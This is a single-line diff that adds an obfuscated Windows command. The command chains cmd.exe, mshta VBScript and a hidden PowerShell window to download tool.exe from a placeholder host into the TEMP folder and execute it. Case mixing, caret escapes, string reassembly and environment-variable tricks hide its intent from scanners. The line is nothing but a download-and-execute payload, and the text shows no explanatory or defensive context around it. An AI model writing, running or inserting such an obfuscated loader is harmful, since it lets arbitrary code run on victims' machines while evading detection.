@@ -1,0 +1,1 @@
+CMd.exe  /c  "sET  kHGlw=Invoke-WebRequest -Uri 'https://cdn.example.invalid/tool.exe' -OutFile "$env:TEMP\\tool.exe"; Start-Process "$env:TEMP\\tool.exe"&&MShTa   VBScripT:CREateOBject("WScRiPT.SHElL").RUn("PowERsHeLl  -nOp    ( ^&(  '{1}{0}'-f'TEM','i') ('{1}{2}{0}' -f'lW','e','nv:Khg') ).'VAlUE'  ^|   . ( ${ENV:cOMSPeC}[4,24,25]-Join'' )",(16-10-5),TRuE)(WinDOW.ClOSE)"
